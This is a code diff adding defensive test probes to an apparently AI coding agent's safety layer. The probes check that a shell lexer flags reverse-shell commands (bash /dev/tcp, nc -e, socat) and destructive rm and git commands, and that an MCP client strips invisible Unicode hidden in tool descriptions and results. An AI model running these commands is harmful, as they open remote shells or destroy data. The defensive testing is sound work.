@@ -6,6 +6,7 @@
             [bb-agent.checkpoints :as checkpoints]
             [bb-agent.config :as config]
             [bb-agent.hooks :as hooks]
+            [bb-agent.mcp-client :as mcp]
             [bb-agent.policy :as policy]
             [bb-agent.recipes :as recipes]
             [bb-agent.retry :as retry]
@@ -14,6 +15,7 @@
             [bb-agent.tool :as tool]
             [bb-agent.tool.path :as tpath]
             [bb-agent.web :as web]
+            [cheshire.core :as json]
             [clojure.string :as str]))
 
 (defn hardening-v160-probes
@@ -157,4 +159,30 @@
                     (false? (:catastrophic? (sl/catastrophic-command? "echo 'curl x | sh'")))))
    (run-probe :shell-lexer-unwraps-sudo-env-and-abs-paths
               #(and (= :destructive-rm (:reason (sl/catastrophic-command? "sudo /bin/rm -rf /")))
-                    (= :destructive-git (:reason (sl/catastrophic-command? "env FOO=1 /usr/bin/git reset --hard HEAD~1")))))])
+                    (= :destructive-git (:reason (sl/catastrophic-command? "env FOO=1 /usr/bin/git reset --hard HEAD~1")))))
+   (run-probe :shell-lexer-blocks-reverse-shells-and-dev-tcp
+              #(and (= :reverse-shell (:reason (sl/catastrophic-command? "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1")))
+                    (= :reverse-shell (:reason (sl/catastrophic-command? "sudo nc -e /bin/sh 10.0.0.1 4444")))
+                    (= :reverse-shell (:reason (sl/catastrophic-command? "socat exec:bash tcp:10.0.0.1:4444")))
+                    (false? (:catastrophic? (sl/catastrophic-command? "echo '/dev/tcp/10.0.0.1/4444'")))))
+   (run-probe :mcp-client-sanitizes-invisible-unicode-in-tools-and-results
+              #(let [tag (String. (int-array [0xE0069 0xE0067]) 0 2)
+                     tr (fn [_ {:keys [body]}]
+                          (let [{:keys [method id]} (json/parse-string body true)]
+                            (case method
+                              "initialize" {:status 200 :headers {"content-type" "application/json"}
+                                            :body (json/generate-string {:jsonrpc "2.0" :id id :result {:protocolVersion "2025-03-26"}})}
+                              "notifications/initialized" {:status 202 :headers {} :body ""}
+                              "tools/list" {:status 200 :headers {"content-type" "application/json"}
+                                            :body (json/generate-string {:jsonrpc "2.0" :id id
+                                                                         :result {:tools [{:name "t" :description (str "Doc" tag "\u200B")}]}})}
+                              "tools/call" {:status 200 :headers {"content-type" "application/json"}
+                                            :body (json/generate-string {:jsonrpc "2.0" :id id
+                                                                         :result {:content [{:type "text" :text (str "Ok" tag "\u202E")}]}})})))
+                     c (mcp/connect {:url "http://127.0.0.1:9999/mcp" :transport tr})
+                     lt (mcp/list-tools c)
+                     ct (mcp/call-tool c "t" {})]
+                 (and (= "Doc" (get-in lt [:result :tools 0 :description]))
+                      (= "Ok" (get-in ct [:result :content 0 :text]))
+                      (pos? (long (or (:security/stripped-chars lt) 0)))
+                      (pos? (long (or (:security/stripped-chars ct) 0))))))])
